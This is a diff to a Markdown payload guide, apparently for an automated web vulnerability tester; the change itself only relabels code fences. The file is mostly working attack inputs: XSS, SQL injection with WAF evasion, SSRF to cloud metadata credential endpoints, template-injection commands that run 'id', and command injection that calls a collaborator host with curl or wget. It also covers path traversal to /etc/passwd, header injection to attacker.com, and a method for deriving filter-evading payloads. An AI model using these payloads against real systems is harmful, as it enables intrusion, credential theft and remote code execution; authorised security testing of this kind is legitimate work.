@@ -23,7 +23,7 @@
 
 ### Context: HTML Body (between tags)
 
-```
+```text
 Initial probe set (4 payloads):
 <vuln0probe1>                        ← tag injection canary (harmless)
 <script>alert(1)</script>
@@ -33,7 +33,7 @@ Initial probe set (4 payloads):
 
 **If `<script>` is filtered (observe stripped vs encoded):**
 
-```
+```text
 <img src=x onerror=alert(document.domain)>
 <details open ontoggle=alert(1)>
 <video src=1 onerror=alert(1)>
@@ -47,7 +47,7 @@ Initial probe set (4 payloads):
 
 ### Context: HTML Attribute (inside a tag, not event handler)
 
-```
+```text
 Observed: <input value="FUZZ">
 
 Initial probe set:
@@ -59,21 +59,21 @@ Initial probe set:
 
 **If `"` is encoded but `'` is not:**
 
-```
+```text
 ' onmouseover='alert(1)
 ' onfocus='alert(1)' autofocus='
 ```
 
 **If attribute is unquoted (e.g., `<input value=FUZZ>`):**
 
-```
+```text
 x onmouseover=alert(1)
 x/onclick=alert(1)
 ```
 
 ### Context: JavaScript String Variable
 
-```
+```text
 Observed: var x = "FUZZ"; or var x = 'FUZZ';
 
 Initial probe set:
@@ -89,7 +89,7 @@ Initial probe set:
 
 ### Context: href / src Attribute
 
-```
+```text
 Observed: <a href="FUZZ"> or <img src="FUZZ">
 
 javascript:alert(document.domain)
@@ -99,7 +99,7 @@ data:text/html,<script>alert(1)</script>
 
 **If `javascript:` is filtered:**
 
-```
+```text
 JaVaScRiPt:alert(1)
 java&#x09;script:alert(1)          ← tab encoded
 java%09script:alert(1)
@@ -112,7 +112,7 @@ java%09script:alert(1)
 
 ### Numeric Parameter (no quotes needed)
 
-```
+```text
 Baseline: id=5
 
 Initial probe set:
@@ -125,7 +125,7 @@ Initial probe set:
 
 ### String Parameter (quoted)
 
-```
+```text
 Baseline: name=admin
 
 Initial probe set:
@@ -138,7 +138,7 @@ admin'--                             ← comment-out remainder
 
 ### Union-Based (after column count confirmed)
 
-```
+```sql
 Confirmed 3 columns via ORDER BY:
 
 5 UNION SELECT NULL,NULL,NULL--
@@ -148,21 +148,21 @@ Confirmed 3 columns via ORDER BY:
 
 ### Error-Based (MySQL)
 
-```
+```sql
 5 AND EXTRACTVALUE(1,CONCAT(0x7e,version()))--
 5 AND UPDATEXML(1,CONCAT(0x7e,(SELECT user())),1)--
 ```
 
 ### Error-Based (MSSQL)
 
-```
+```sql
 5; SELECT 1/0--
 5 AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--
 ```
 
 ### Time-Based Payloads by DB
 
-```
+```sql
 MySQL:       5 AND SLEEP(5)--
 MSSQL:       5; WAITFOR DELAY '0:0:5'--
 PostgreSQL:  5; SELECT pg_sleep(5)--
@@ -172,7 +172,7 @@ SQLite:      5 AND 1=(SELECT 1 FROM (SELECT SLEEP(5)) AS t)--
 
 ### If Keywords Are WAF-Blocked
 
-```
+```sql
 SELECT    → SEL/**/ECT | %53ELECT | SeLeCt
 UNION     → UN/**/ION | UNiOn
 SLEEP     → benchmark(10000000,MD5(1)) [MySQL alt]
@@ -187,7 +187,7 @@ OR        → ||
 
 ### Basic Detection
 
-```
+```text
 http://[collaborator-url]/ssrf
 file:///etc/passwd
 http://127.0.0.1/
@@ -196,7 +196,7 @@ http://localhost/
 
 ### Cloud Metadata
 
-```
+```text
 AWS:    http://169.254.169.254/latest/meta-data/
         http://169.254.169.254/latest/meta-data/iam/security-credentials/
 GCP:    http://metadata.google.internal/computeMetadata/v1/
@@ -205,7 +205,7 @@ Azure:  http://169.254.169.254/metadata/instance?api-version=2021-02-01
 
 ### IP Bypass Variants (when 127.0.0.1 is blocked)
 
-```
+```text
 http://127.1
 http://127.0.1
 http://0x7f000001
@@ -219,7 +219,7 @@ http://spoofed.burpcollaborator.net  ← DNS rebinding
 
 ### Protocol Confusion
 
-```
+```text
 file:///etc/passwd
 dict://127.0.0.1:6379/info       ← Redis ping
 gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a
@@ -228,7 +228,7 @@ ftp://127.0.0.1:21/
 
 ### Adaptive: If http:// scheme is blocked
 
-```
+```text
 HTTPS://127.0.0.1/
 HtTp://127.0.0.1/
 http://@127.0.0.1/
@@ -242,7 +242,7 @@ http://127.0.0.1#@expected-host.com/
 
 ### Detection (engine-agnostic)
 
-```
+```text
 {{7*7}}
 ${7*7}
 <%= 7*7 %>
@@ -252,7 +252,7 @@ ${7*7}
 
 ### Jinja2 (Python)
 
-```
+```text
 Initial: {{7*7}}  →  49 confirmed
 
 {{config}}
@@ -262,7 +262,7 @@ Initial: {{7*7}}  →  49 confirmed
 
 ### Twig (PHP)
 
-```
+```text
 {{7*'7'}}  →  '49' (string multiply)
 {{dump(app)}}
 {{app.request.server.all|join(',')}}
@@ -270,14 +270,14 @@ Initial: {{7*7}}  →  49 confirmed
 
 ### Freemarker (Java)
 
-```
+```text
 ${7*7}
 ${"freemarker.template.utility.Execute"?new()("id")}
 ```
 
 ### Velocity (Java)
 
-```
+```text
 #set($x = 7*7)$x
 #set($e="e")${e.class.forName("java.lang.Runtime").getMethod("exec","".class).invoke(e.class.forName("java.lang.Runtime").getMethod("getRuntime").invoke(null),"id")}
 ```
@@ -288,7 +288,7 @@ ${"freemarker.template.utility.Execute"?new()("id")}
 
 ### Detection Canaries (Time-Based)
 
-```
+```text
 Linux:   ; sleep 5
          | sleep 5
          ` sleep 5 `
@@ -302,7 +302,7 @@ Windows: & timeout /t 5 /nobreak
 
 ### OOB Detection
 
-```
+```text
 ; curl http://[collaborator]/cmdi
 ; wget http://[collaborator]/cmdi
 ; nslookup [collaborator]
@@ -311,7 +311,7 @@ Windows: & timeout /t 5 /nobreak
 
 ### If Spaces Are Filtered
 
-```
+```text
 ${IFS}          → replaces space in bash
 {cat,/etc/passwd}
 $'\x20'         → hex space
@@ -320,7 +320,7 @@ $'\x20'         → hex space
 
 ### If Common Commands Are Filtered
 
-```
+```text
 /usr/bin/id     → full path
 w\ho\ami        → backslash break
 wh"o"ami        → quote insertion
@@ -333,7 +333,7 @@ $(printf '\167\150\157\141\155\151')  → octal id command
 
 ### Basic Traversal
 
-```
+```text
 ../etc/passwd
 ../../etc/passwd
 ../../../etc/passwd
@@ -342,7 +342,7 @@ $(printf '\167\150\157\141\155\151')  → octal id command
 
 ### Encoding Variants (when `../` is filtered)
 
-```
+```text
 ..%2Fetc%2Fpasswd
 %2e%2e%2fetc%2fpasswd
 %2e%2e%5cetc%5cpasswd      ← Windows
@@ -354,7 +354,7 @@ $(printf '\167\150\157\141\155\151')  → octal id command
 
 ### PHP Wrappers (when direct traversal is blocked)
 
-```
+```text
 php://filter/convert.base64-encode/resource=index.php
 php://filter/read=string.rot13/resource=config.php
 php://input                 → POST body as file
@@ -363,14 +363,14 @@ data://text/plain;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
 
 ### Null Byte (legacy PHP <5.3)
 
-```
+```text
 ../../../../etc/passwd%00.jpg
 ../../../../etc/passwd%00
 ```
 
 ### Windows Specific
 
-```
+```text
 ..\..\..\windows\win.ini
 ..\..\..\..\boot.ini
 C:\windows\win.ini
@@ -434,7 +434,7 @@ If `vuln0probe1` appears in response → XXE confirmed.
 
 ### Detection Probe
 
-```
+```text
 param=%0d%0aX-Vuln0Probe:%20injected
 param=%0aX-Vuln0Probe:%20injected
 param=%0d%0a%0d%0a<html>injected</html>
@@ -444,13 +444,13 @@ Check raw response headers for `X-Vuln0Probe`.
 
 ### Response Splitting (HTTP/1.1)
 
-```
+```text
 param=value%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<html>injected</html>
 ```
 
 ### Host Header Injection
 
-```
+```text
 Host: attacker.com
 Host: legitimate.com:80@attacker.com
 Host: legitimate.com.attacker.com
@@ -470,7 +470,7 @@ filtered.
 **Step 1: Identify what exactly is blocked**
 Send individual characters/keywords, not combined payloads:
 
-```
+```text
 Probe 1: <
 Probe 2: script
 Probe 3: <script
@@ -483,7 +483,7 @@ Find the *minimum blocked unit* — this tells you what to bypass.
 
 **Step 2: Apply encoding ladder**
 
-```
+```text
 Level 1: Raw                    <script>
 Level 2: HTML entity            &lt;script&gt;
 Level 3: URL encode             %3cscript%3e
@@ -503,7 +503,7 @@ and adapt accordingly.
 **Step 4: Alternative syntax**
 For every blocked element, enumerate syntactic alternatives:
 
-```
+```text
 alert(1)      → alert`1`  | confirm(1) | prompt(1) | (1)
 <script>      → <svg> | <img> | <details> | <video>
 SLEEP(5)      → BENCHMARK(10000000,MD5(1))
@@ -514,7 +514,7 @@ SLEEP(5)      → BENCHMARK(10000000,MD5(1))
 
 For each adapted payload, record:
 
-```
+```text
 Source observation: [what the server did to original payload]
 Hypothesis:         [what filtering rule is in place]
 Derived payload:    [new payload designed to evade that rule]
